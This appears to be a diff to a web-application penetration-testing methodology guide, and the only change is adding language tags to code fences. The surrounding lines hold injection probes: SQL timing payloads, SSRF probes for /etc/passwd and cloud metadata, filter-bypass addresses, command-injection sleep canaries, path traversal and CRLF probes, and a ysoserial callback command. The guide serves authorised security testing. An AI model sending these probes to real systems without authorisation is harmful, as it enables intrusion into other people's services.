@@ -40,7 +40,7 @@
 
 ### Classification Output
 
-```
+```text
 Context: HTML body → vectors: tag injection, event handler injection
 Context: HTML attribute → vectors: attribute breakout, event handler
 Context: JS string → vectors: string escape, script injection
@@ -66,7 +66,7 @@ Context: URL parameter passed to href/src → vectors: javascript: URI
 
 Send these to identify the database engine:
 
-```
+```sql
 MySQL:      ' AND SLEEP(3)--
 MSSQL:      '; WAITFOR DELAY '0:0:3'--
 PostgreSQL: '; SELECT pg_sleep(3)--
@@ -101,7 +101,7 @@ SQLite:     ' AND 1=(SELECT 1 FROM sqlite_master LIMIT 1)--
 
 Use a Burp Collaborator / interactsh URL:
 
-```
+```text
 http://your-collaborator-id.oastify.com/ssrf-probe
 file:///etc/passwd
 http://169.254.169.254/latest/meta-data/
@@ -111,7 +111,7 @@ http://[::1]:80/
 
 ### Bypass Patterns for URL Filters
 
-```
+```text
 http://127.0.0.1           → blocked
 http://127.1                → often bypassed
 http://0x7f000001          → hex IP
@@ -136,7 +136,7 @@ http://localhost            → hostname alias
 
 ### Engine Fingerprinting Decision Tree
 
-```
+```text
 {{7*7}} → 49?
   YES → try {{7*'7'}}
         '7777777' → Jinja2
@@ -162,7 +162,7 @@ http://localhost            → hostname alias
 
 ### Detection Canaries (Time-Based, Low-Risk)
 
-```
+```text
 ; sleep 5
 | sleep 5
 ` sleep 5 `
@@ -172,7 +172,7 @@ $(sleep 5)
 
 ### Shell Metachar Test Order
 
-```
+```text
 ;   →   |   →   &   →   `   →   $()   →   \n (newline)   →   %0a
 ```
 
@@ -192,7 +192,7 @@ $(sleep 5)
 
 ### Traversal Depth Probes
 
-```
+```text
 ../
 ../../
 ../../../
@@ -204,7 +204,7 @@ $(sleep 5)
 
 ### Windows Path Probes
 
-```
+```text
 ..\..\..\windows\win.ini
 ..\..\..\..\boot.ini
 %WINDIR%\win.ini
@@ -276,7 +276,7 @@ Then escalate:
 
 ### CRLF Probe
 
-```
+```text
 param=%0d%0aX-Injected-Header:%20vuln0probe1
 ```
 
@@ -300,7 +300,7 @@ Check response headers for `X-Injected-Header`.
 
 Use ysoserial's `URLDNS` gadget — triggers a DNS lookup only, no code execution:
 
-```
+```text
 java -jar ysoserial.jar URLDNS "http://your-collaborator.oastify.com" | base64
 ```
 
@@ -336,7 +336,7 @@ Business logic flaws require understanding *intended* behavior first. Ask:
 
 After completing Phase 3, produce:
 
-```
+```text
 Parameter:     [name + location]
 Baseline:      [summary of normal behavior]
 Canary result: [what changed when canary was sent]
